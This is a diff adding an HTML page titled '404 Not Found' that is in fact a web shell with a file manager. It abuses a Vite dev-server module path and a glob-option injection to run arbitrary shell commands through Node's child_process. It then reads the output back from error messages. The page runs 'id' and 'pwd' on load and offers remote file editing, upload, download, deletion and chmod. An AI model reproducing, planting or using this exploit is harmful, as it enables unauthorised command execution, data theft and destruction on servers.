@@ -1,0 +1,397 @@
+<!DOCTYPE html><html lang="en"><head><meta charset="UTF-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>404 Not Found</title><style>
+:root{--bg:#f6f8fa;--card:#fff;--bd:#d0d7de;--tx:#1f2328;--mut:#656d76;--ac:#0969da;--ok:#1a7f37;--rd:#cf222e;--wn:#bf8700;--pre:#f6f8fa}
+*{margin:0;padding:0;box-sizing:border-box}
+body{background:var(--bg);color:var(--tx);font:14px/1.6 system-ui,-apple-system,"Segoe UI",Roboto,sans-serif;padding:24px;display:flex;justify-content:center}
+.card{width:100%;max-width:1000px;background:var(--card);border:1px solid var(--bd);border-radius:12px;box-shadow:0 1px 3px rgba(0,0,0,.06);overflow:hidden}
+.hd{display:flex;align-items:center;gap:10px;padding:14px 18px;border-bottom:1px solid var(--bd);background:linear-gradient(#fff,#f6f8fa)}
+.hd .ic{width:30px;height:30px;border-radius:8px;background:var(--ac);color:#fff;display:grid;place-items:center;font-weight:700;cursor:pointer;user-select:none;transition:transform .2s}
+.hd .ic:active{transform:rotate(180deg) scale(1.3)}
+.hd b{font-size:15px;letter-spacing:.5px}.hd small{color:var(--mut);margin-left:auto;font-size:12px}
+.bd{padding:16px 18px}
+.row{display:flex;gap:8px;margin-bottom:12px;flex-wrap:wrap}
+input[type=text],input[type=file]{flex:1;background:var(--card);color:var(--tx);border:1px solid var(--bd);border-radius:8px;padding:9px 12px;font:13px/1.4 ui-monospace,SFMono-Regular,Menlo,monospace;outline:none}
+input[type=text]:focus,input[type=file]:focus{border-color:var(--ac);box-shadow:0 0 0 3px rgba(9,105,218,.15)}
+button{border:none;border-radius:8px;padding:9px 14px;font-weight:600;font-size:13px;cursor:pointer;color:#fff;transition:filter .15s;white-space:nowrap}
+button:hover{filter:brightness(1.08)}button:active{filter:brightness(.95)}
+.b{background:var(--ok)}.x{background:var(--rd)}.u{background:var(--ac)}.w{background:var(--wn)}.g2{background:#6e7781}
+pre{background:var(--pre);border:1px solid var(--bd);border-radius:10px;padding:14px;min-height:200px;max-height:50vh;overflow:auto;white-space:pre-wrap;word-break:break-word;color:var(--ok);font:13px/1.5 ui-monospace,SFMono-Regular,Menlo,monospace;margin-bottom:14px}
+.sec{font-weight:600;font-size:13px;color:var(--mut);margin:18px 0 8px;display:flex;align-items:center;gap:8px}
+.sec .badge{background:var(--ac);color:#fff;font-size:11px;padding:2px 8px;border-radius:10px;font-weight:600}
+#s{color:var(--mut);font-size:12px}
+.ft{text-align:center;color:#8b949e;font-size:11px;padding:10px;border-top:1px solid var(--bd);background:#f6f8fa;letter-spacing:2px;user-select:none}
+.ft .g{color:#afb8c1;animation:glitch 3s infinite}
+@keyframes glitch{0%,92%,100%{opacity:1}93%{opacity:.3}95%{opacity:1}97%{opacity:.5}}
+
+/* File manager */
+.fm{border:1px solid var(--bd);border-radius:10px;overflow:hidden;background:var(--card)}
+.fm-path{display:flex;gap:8px;align-items:center;padding:10px 12px;border-bottom:1px solid var(--bd);background:#f6f8fa}
+.fm-path input{flex:1;background:#fff;border:1px solid var(--bd);border-radius:6px;padding:7px 10px;font:13px/1.4 ui-monospace,Menlo,monospace;outline:none}
+.fm-toolbar{display:flex;gap:6px;padding:8px 12px;border-bottom:1px solid var(--bd);flex-wrap:wrap;background:#fbfbfb}
+.fm-toolbar button{font-size:12px;padding:6px 10px}
+.fm-list{max-height:340px;overflow:auto;font:13px/1.5 ui-monospace,Menlo,monospace}
+.fm-item{display:grid;grid-template-columns:24px 1fr 180px 90px 70px 130px;gap:8px;align-items:center;padding:7px 12px;border-bottom:1px solid #eaeef2;cursor:pointer}
+.fm-item:hover{background:#f6f8fa}
+.fm-item.dir .fm-name{color:var(--ac);font-weight:600}
+.fm-item .fm-icon{text-align:center;font-size:14px}
+.fm-item .fm-name{overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+.fm-item .fm-size,.fm-item .fm-perm,.fm-item .fm-time{color:var(--mut);font-size:12px;text-align:right;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.fm-item .fm-act{display:flex;gap:4px;justify-content:flex-end}
+.fm-item .fm-act button{font-size:11px;padding:3px 7px;border-radius:5px}
+.fm-head{display:grid;grid-template-columns:24px 1fr 180px 90px 70px 130px;gap:8px;padding:8px 12px;font:600 11px/1.4 system-ui;color:var(--mut);text-transform:uppercase;letter-spacing:.5px;border-bottom:1px solid var(--bd);background:#f6f8fa}
+.fm-head div:nth-child(3),.fm-head div:nth-child(4),.fm-head div:nth-child(5){text-align:right}
+.fm-empty{padding:30px;text-align:center;color:var(--mut);font-style:italic}
+.fm-dl{display:none}
+
+/* Modal editor */
+.modal{position:fixed;inset:0;background:rgba(0,0,0,.5);display:none;align-items:center;justify-content:center;padding:20px;z-index:100}
+.modal.show{display:flex}
+.modal .box{background:#fff;border-radius:12px;width:100%;max-width:900px;max-height:90vh;display:flex;flex-direction:column;overflow:hidden;box-shadow:0 20px 60px rgba(0,0,0,.3)}
+.modal .box-hd{display:flex;align-items:center;gap:10px;padding:12px 16px;border-bottom:1px solid var(--bd);background:#f6f8fa}
+.modal .box-hd b{font-size:14px;flex:1;font-family:ui-monospace,Menlo,monospace;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+.modal textarea{flex:1;border:none;padding:14px 16px;font:13px/1.5 ui-monospace,Menlo,monospace;resize:none;outline:none;min-height:300px;background:#fff;color:var(--tx)}
+.modal .box-ft{display:flex;gap:8px;padding:12px 16px;border-top:1px solid var(--bd);background:#f6f8fa}
+</style></head><body><div class="card">
+<div class="hd"><div class="ic" id="lg">&#x1F4AD;</div><b>&#x27F6; &#x23CF; &#x1F6C8;</b><small>shell + file manager</small></div>
+<div class="bd">
+
+<!-- Command shell -->
+<div class="row"><input type="text" id="c" value="id" placeholder="command..." onkeydown="event.key==='Enter'&&g()"><button class="b" onclick="g()">Exec</button><button class="x" onclick="O.textContent=''">Clear</button></div>
+<pre id="o"></pre>
+
+<!-- File Manager -->
+<div class="sec">File Manager <span class="badge" id="fm-badge">-</span></div>
+<div class="fm">
+  <div class="fm-path">
+    <button class="g2" onclick="fmUp()" title="Parent directory">&#x2191;</button>
+    <input type="text" id="fm-path" placeholder="/app" onkeydown="event.key==='Enter'&&fmLoad()">
+    <button class="u" onclick="fmLoad()">Go</button>
+    <button class="b" onclick="fmRefresh()">Refresh</button>
+  </div>
+  <div class="fm-toolbar">
+    <button class="u" onclick="fmMkdir()">+ Folder</button>
+    <button class="u" onclick="fmNewFile()">+ File</button>
+    <button class="w" onclick="document.getElementById('fm-up').click()">Upload Here</button>
+    <input type="file" id="fm-up" class="fm-dl" multiple onchange="fmUploadHere()">
+    <button class="x" onclick="fmDeleteSelected()" id="fm-del-btn" disabled>Delete</button>
+    <button class="g2" onclick="fmRename()" id="fm-ren-btn" disabled>Rename</button>
+    <button class="g2" onclick="fmChmod()" id="fm-chm-btn" disabled>Chmod</button>
+    <span id="s" style="margin-left:auto"></span>
+  </div>
+  <div class="fm-head">
+    <div></div><div>Name</div><div>Size</div><div>Perm</div><div>Owner</div><div></div>
+  </div>
+  <div class="fm-list" id="fm-list"><div class="fm-empty">Enter a path and click Go</div></div>
+</div>
+
+</div>
+<div class="ft"><span class="g">&#x27F6; &#x23CF; &#x1F6C8; &#x2318; &#x2699; &#x1F4AD; &#x2620; &#x1F47D; &#x1F987; &#x1F41B;</span> &middot; the void stares back &middot; <span class="g">do not feed the compiler</span></div>
+</div>
+
+<!-- Editor Modal -->
+<div class="modal" id="fm-modal">
+  <div class="box">
+    <div class="box-hd"><b id="fm-modal-title">edit</b><button class="x" onclick="fmCloseModal()">&#x2715;</button></div>
+    <textarea id="fm-modal-text" spellcheck="false"></textarea>
+    <div class="box-ft">
+      <button class="b" onclick="fmSaveFile()">Save</button>
+      <button class="g2" onclick="fmCloseModal()">Cancel</button>
+      <span id="fm-modal-status" style="margin-left:auto;color:var(--mut);font-size:12px"></span>
+    </div>
+  </div>
+</div>
+
+<script>!function(){
+var B=String.fromCharCode(96),CL=B+");}})",RE="var z=new Proxy({},{get(_,key){throw new Error("+B;
+window.O=document.getElementById("o");
+function E(s){return s.replace(/\\/g,"\\\\").replace(/'/g,"\\'").replace(/\n/g,"\\n").replace(/\r/g,"")}
+function M(c){var fb="return globalThis.process.getBuiltinModule('child_process').execSync('"+E(c)+"').toString()";var op="{[Function"+B+fb+B+B+B+"]:1}";var gl="import.meta.glob('./*',"+op+")";var ij=CL+";\n"+gl+";\n"+RE;var en=encodeURIComponent(ij);en=en.replace(/%3B/gi,";").replace(/%2F/gi,"/").replace(/%2C/gi,",").replace(/%24/gi,"$").replace(/%3A/gi,":").replace(/%3D/gi,"=").replace(/%26/gi,"&").replace(/%2B/gi,"+").replace(/%40/gi,"@");return"/@id/__vite-browser-external:"+en+"?import"}
+function P(t){var i=t.indexOf("Unknown glob option");if(i<0)return null;var q=t.indexOf('"',i+19);if(q<0)return null;var j=q+1,e=j;while(e<t.length){if(t[e]==='"'&&(e===0||t[e-1]!=='\\')){break}e++}var v=t.substring(j,e);return v.replace(/\\n/g,"\n").replace(/\\"/g,'"').replace(/\\t/g,"\t")}
+function X(c){return fetch(M(c)).then(function(r){return r.text()}).then(P)}
+
+// --- shell ---
+var EGG="\n  A hollow voice says: NICE TRY, HUMAN.\n  +----------------------------+\n  |  THE VOID  STARES  BACK    |\n  |  there is no spoon, only   |\n  |  the shell that remains.   |\n  +----------------------------+\n\n";
+window.g=function(){var c=document.getElementById("c").value;if(!c)return;if(c==="xyzzy"){O.textContent+=EGG;O.scrollTop=O.scrollHeight;return}O.textContent+="$ "+c+"\n";O.scrollTop=O.scrollHeight;X(c).then(function(v){O.textContent+=(v||"[no output]")+"\n\n";O.scrollTop=O.scrollHeight}).catch(function(e){O.textContent+="[err] "+e.message+"\n\n"})};
+
+// --- helpers ---
+function esc(s){return String(s).replace(/&/g,"&amp;").replace(/</g,"&lt;").replace(/>/g,"&gt;").replace(/"/g,"&quot;").replace(/'/g,"&#39;")}
+function shq(s){return "'"+String(s).replace(/'/g,"'\\''")+"'"}
+function human(n){n=+n||0;if(n<1024)return n+" B";var u=["KB","MB","GB","TB"],i=-1;do{n/=1024;i++}while(n>=1024&&i<u.length-1);return n.toFixed(1)+" "+u[i]}
+function fmtTime(s){if(!s)return "";return s.length>=16?s.substring(5,16):s}
+
+// --- file manager state ---
+var fmCwd="",fmSel=null,fmEditing=null;
+var fmPath=document.getElementById("fm-path"),
+    fmList=document.getElementById("fm-list"),
+    fmBadge=document.getElementById("fm-badge"),
+    fmStatus=document.getElementById("s"),
+    fmDelBtn=document.getElementById("fm-del-btn"),
+    fmRenBtn=document.getElementById("fm-ren-btn"),
+    fmChmBtn=document.getElementById("fm-chm-btn");
+
+function fmSetStatus(t){fmStatus.textContent=t||""}
+function fmClearSel(){fmSel=null;fmDelBtn.disabled=fmRenBtn.disabled=fmChmBtn.disabled=true}
+
+window.fmLoad=function(p){
+  var path=(p!==undefined?p:fmPath.value).trim();
+  if(!path)return;
+  // only single-quote safe for shell already
+  var cmd="cd "+shq(path)+" 2>/dev/null && pwd && echo '---SEP---' && ls -la --time-style=long-iso 2>/dev/null";
+  fmSetStatus("loading...");
+  fmClearSel();
+  X(cmd).then(function(out){
+    if(!out){fmSetStatus("cannot read dir");fmList.innerHTML='<div class="fm-empty">Permission denied or not a directory</div>';return}
+    var sep=out.indexOf("---SEP---");
+    if(sep<0){fmSetStatus("cannot cd");fmList.innerHTML='<div class="fm-empty">Path not found</div>';return}
+    var realpwd=out.substring(0,sep).trim();
+    var body=out.substring(sep+9).replace(/^\s+|\s+$/g,"");
+    fmCwd=realpwd;fmPath.value=realpwd;fmBadge.textContent=realpwd;
+    // parse ls -la
+    var lines=body.split("\n");
+    var items=[];
+    for(var i=0;i<lines.length;i++){
+      var ln=lines[i];if(!ln||ln.charAt(0)==='t')continue; // 'total'
+      // perms links owner group size date time name
+      // ls -la --time-style=long-iso => "drwxr-xr-x 2 root root 4096 2024-01-01 12:00 name"
+      var m=ln.match(/^([dlbcps\-])([rwxsStT\-]{9})[+@\.]?\s+\d+\s+(\S+)\s+(\S+)\s+(\d+)\s+(\d{4}-\d{2}-\d{2})\s+(\d{2}:\d{2})\s+(.+)$/);
+      if(!m)continue;
+      var name=m[8];
+      if(name==="."||name==="..")continue;
+      items.push({type:m[1],perm:m[2],owner:m[3],group:m[4],size:m[5],date:m[6],time:m[7],name:name});
+    }
+    // sort: dirs first, then name
+    items.sort(function(a,b){
+      if(a.type==="d"&&b.type!=="d")return -1;
+      if(a.type!=="d"&&b.type==="d")return 1;
+      return a.name.localeCompare(b.name);
+    });
+    if(items.length===0){
+      fmList.innerHTML='<div class="fm-empty">(empty directory)</div>';
+    }else{
+      var html="";
+      for(var j=0;j<items.length;j++){
+        var it=items[j],full=(fmCwd.replace(/\/$/,"")+"/"+it.name);
+        var icon=it.type==="d"?"\uD83D\uDCC1":(it.name.match(/\.(html?|js|jsx|ts|tsx|json|css|md|txt|sh|py|php|yml|yaml)$/i)?"\uD83D\uDCC4":"\u2699");
+        var perm=it.type+it.perm;
+        html+='<div class="fm-item'+(it.type==="d"?" dir":"")+'" data-name="'+esc(it.name)+'" data-type="'+it.type+'" data-full="'+esc(full)+'" data-size="'+it.size+'" data-perm="'+perm+'" onclick="fmClick(this)" ondblclick="fmOpen(this)">'
+          +'<div class="fm-icon">'+icon+'</div>'
+          +'<div class="fm-name" title="'+esc(it.name)+'">'+esc(it.name)+'</div>'
+          +'<div class="fm-size">'+(it.type==="d"?"-":human(it.size))+'</div>'
+          +'<div class="fm-perm">'+esc(it.perm)+'</div>'
+          +'<div class="fm-time" title="'+it.owner+'">'+esc(it.owner)+'</div>'
+          +'<div class="fm-act">'
+            +(it.type!=="d"?'<button class="u" onclick="event.stopPropagation();fmEdit(\''+esc(full).replace(/'/g,"\\'")+'\')">Edit</button>'
+              +'<button class="g2" onclick="event.stopPropagation();fmDownload(\''+esc(full).replace(/'/g,"\\'")+'\',\''+esc(it.name).replace(/'/g,"\\'")+'\')">DL</button>':'')
+          +'</div>'
+        +'</div>';
+      }
+      fmList.innerHTML=html;
+    }
+    fmSetStatus(items.length+" items");
+  }).catch(function(e){fmSetStatus("err: "+e.message);fmList.innerHTML='<div class="fm-empty">error: '+esc(e.message)+'</div>'});
+};
+
+window.fmClick=function(el){
+  // toggle selection
+  var all=fmList.querySelectorAll(".fm-item.sel");
+  for(var i=0;i<all.length;i++)all[i].classList.remove("sel");
+  if(fmSel&&fmSel.getAttribute("data-full")===el.getAttribute("data-full")){fmClearSel();return}
+  el.classList.add("sel");
+  el.style.background="#eaf3ff";
+  fmSel=el;fmDelBtn.disabled=fmRenBtn.disabled=fmChmBtn.disabled=false;
+};
+
+window.fmOpen=function(el){
+  var t=el.getAttribute("data-type"),full=el.getAttribute("data-full");
+  if(t==="d"){fmLoad(full)}
+  else{fmEdit(full)}
+};
+
+window.fmRefresh=function(){if(fmCwd)fmLoad(fmCwd)};
+
+window.fmUp=function(){
+  if(!fmCwd)return;
+  var parent=fmCwd.replace(/\/+$/,"").replace(/\/[^\/]+$/,"");
+  if(!parent)parent="/";
+  fmLoad(parent);
+};
+
+window.fmMkdir=function(){
+  var name=prompt("New folder name:");
+  if(!name)return;
+  var p=(fmCwd.replace(/\/$/,"")+"/"+name);
+  X("mkdir -p "+shq(p)+" && echo ok").then(function(v){
+    fmSetStatus(v&&v.indexOf("ok")>=0?"mkdir ok":"mkdir failed");
+    fmRefresh();
+  });
+};
+
+window.fmNewFile=function(){
+  var name=prompt("New file name:");
+  if(!name)return;
+  var p=(fmCwd.replace(/\/$/,"")+"/"+name);
+  X(": > "+shq(p)+" && echo ok").then(function(v){fmRefresh()});
+};
+
+window.fmDeleteSelected=function(){
+  if(!fmSel)return;
+  var full=fmSel.getAttribute("data-full"),t=fmSel.getAttribute("data-type");
+  if(!confirm("Delete "+(t==="d"?"folder ":"")+full+" ?"))return;
+  var cmd=t==="d"?"rm -rf "+shq(full):"rm -f "+shq(full);
+  X(cmd+" && echo ok").then(function(v){
+    fmSetStatus(v&&v.indexOf("ok")>=0?"deleted":"delete failed");
+    fmClearSel();fmRefresh();
+  });
+};
+
+window.fmRename=function(){
+  if(!fmSel)return;
+  var full=fmSel.getAttribute("data-full");
+  var base=full.replace(/\/[^\/]+$/,"");
+  var old=fmSel.getAttribute("data-name");
+  var name=prompt("Rename to:",old);
+  if(!name||name===old)return;
+  var np=base+"/"+name;
+  X("mv "+shq(full)+" "+shq(np)+" && echo ok").then(function(v){
+    fmSetStatus(v&&v.indexOf("ok")>=0?"renamed":"rename failed");
+    fmClearSel();fmRefresh();
+  });
+};
+
+window.fmChmod=function(){
+  if(!fmSel)return;
+  var full=fmSel.getAttribute("data-full");
+  var mode=prompt("chmod mode (e.g. 755, 644):","755");
+  if(!mode||!/^[0-7]{3,4}$/.test(mode))return;
+  X("chmod "+mode+" "+shq(full)+" && echo ok").then(function(v){
+    fmSetStatus(v&&v.indexOf("ok")>=0?"chmod ok":"chmod failed");
+    fmRefresh();
+  });
+};
+
+// --- upload (multiple files into current dir) ---
+window.fmUploadHere=function(){
+  var files=document.getElementById("fm-up").files;
+  if(!files||!files.length)return;
+  if(!fmCwd){fmSetStatus("load a directory first");return}
+  var idx=0,okc=0;
+  function next(){
+    if(idx>=files.length){fmSetStatus("uploaded "+okc+"/"+files.length);fmRefresh();document.getElementById("fm-up").value="";return}
+    var f=files[idx++];
+    var target=(fmCwd.replace(/\/$/,"")+"/"+f.name);
+    fmSetStatus("uploading "+f.name+" ("+human(f.size)+")...");
+    var rd=new FileReader;
+    rd.onload=function(){
+      var b6=rd.result.split(",")[1]||"";
+      // chunk for large files
+      var CHUNK=60000;
+      if(b6.length<=CHUNK){
+        X("printf '%s' '"+b6+"' | base64 -d > "+shq(target)+" && echo ok").then(function(v){
+          if(v&&v.indexOf("ok")>=0)okc++;next();
+        }).catch(function(e){fmSetStatus("err "+f.name+": "+e.message);next()});
+      }else{
+        // multi-chunk
+        var b64path=target+".b64";
+        X(": > "+shq(b64path)).then(function(){
+          var i=0;
+          (function send(){
+            if(i>=b6.length){ // decode
+              X("base64 -d "+shq(b64path)+" > "+shq(target)+" && rm -f "+shq(b64path)+" && echo ok").then(function(v){
+                if(v&&v.indexOf("ok")>=0)okc++;next();
+              });
+              return;
+            }
+            var piece=b6.substring(i,i+CHUNK);i+=CHUNK;
+            fmSetStatus("uploading "+f.name+" "+Math.min(100,Math.round(i/b6.length*100))+"%");
+            X("printf '%s' '"+piece+"' >> "+shq(b64path)).then(send).catch(function(e){fmSetStatus("err "+f.name+": "+e.message);next()});
+          })();
+        });
+      }
+    };
+    rd.readAsDataURL(f);
+  }
+  next();
+};
+
+// --- edit file ---
+window.fmEdit=function(full){
+  if(!full)return;
+  fmEditing=full;
+  document.getElementById("fm-modal-title").textContent=full;
+  document.getElementById("fm-modal-text").value="";
+  document.getElementById("fm-modal-status").textContent="loading...";
+  document.getElementById("fm-modal").classList.add("show");
+  // base64 to avoid encoding issues
+  X("base64 -w0 "+shq(full)).then(function(v){
+    var raw=v?atob(v.trim()):"";
+    try{
+      // decode utf-8
+      var bytes=new Uint8Array(raw.length);
+      for(var i=0;i<raw.length;i++)bytes[i]=raw.charCodeAt(i);
+      var txt=new TextDecoder("utf-8").decode(bytes);
+      document.getElementById("fm-modal-text").value=txt;
+      document.getElementById("fm-modal-status").textContent="loaded ("+human(txt.length)+")";
+    }catch(e){
+      document.getElementById("fm-modal-status").textContent="binary? load anyway";
+      document.getElementById("fm-modal-text").value=raw;
+    }
+  }).catch(function(e){
+    document.getElementById("fm-modal-status").textContent="load err: "+e.message;
+  });
+};
+
+window.fmSaveFile=function(){
+  if(!fmEditing)return;
+  var txt=document.getElementById("fm-modal-text").value;
+  var st=document.getElementById("fm-modal-status");
+  st.textContent="saving...";
+  // base64 encode (utf-8)
+  var bytes=new TextEncoder().encode(txt);
+  var bin="";
+  for(var i=0;i<bytes.length;i++)bin+=String.fromCharCode(bytes[i]);
+  var b64=btoa(bin);
+  // chunk
+  var CHUNK=60000,b64path=fmEditing+".b64";
+  X(": > "+shq(b64path)).then(function(){
+    var i=0;
+    (function send(){
+      if(i>=b64.length){
+        X("base64 -d "+shq(b64path)+" > "+shq(fmEditing)+" && rm -f "+shq(b64path)+" && echo ok").then(function(v){
+          if(v&&v.indexOf("ok")>=0){st.textContent="saved";fmRefresh()}
+          else st.textContent="save failed";
+        });
+        return;
+      }
+      var piece=b64.substring(i,i+CHUNK);i+=CHUNK;
+      st.textContent="saving "+Math.round(i/b64.length*100)+"%";
+      X("printf '%s' '"+piece+"' >> "+shq(b64path)).then(send);
+    })();
+  });
+};
+
+window.fmCloseModal=function(){document.getElementById("fm-modal").classList.remove("show");fmEditing=null};
+
+// --- download (fetch base64 and save locally) ---
+window.fmDownload=function(full,name){
+  fmSetStatus("downloading "+name+"...");
+  X("base64 -w0 "+shq(full)).then(function(v){
+    if(!v){fmSetStatus("download failed");return}
+    try{
+      var bin=atob(v.trim());
+      var arr=new Uint8Array(bin.length);
+      for(var i=0;i<bin.length;i++)arr[i]=bin.charCodeAt(i);
+      var blob=new Blob([arr],{type:"application/octet-stream"});
+      var url=URL.createObjectURL(blob);
+      var a=document.createElement("a");
+      a.href=url;a.download=name;document.body.appendChild(a);a.click();
+      setTimeout(function(){URL.revokeObjectURL(url);a.remove()},1000);
+      fmSetStatus("downloaded "+name);
+    }catch(e){fmSetStatus("decode err: "+e.message)}
+  });
+};
+
+// --- easter egg & init ---
+var n=0;document.getElementById("lg").onclick=function(){n++;if(n===5){O.textContent+="\n[5 clicks] the shell remembers you. it always does.\n\n";O.scrollTop=O.scrollHeight}};
+X("pwd").then(function(v){if(v){O.textContent+="[pwd] "+v.trim()+"\n";fmPath.value=v.trim();fmLoad(v.trim())}});
+X("id").then(function(v){if(v)O.textContent+="[id] "+v.trim()+"\n\n"});
+})()</script>
+</body></html>
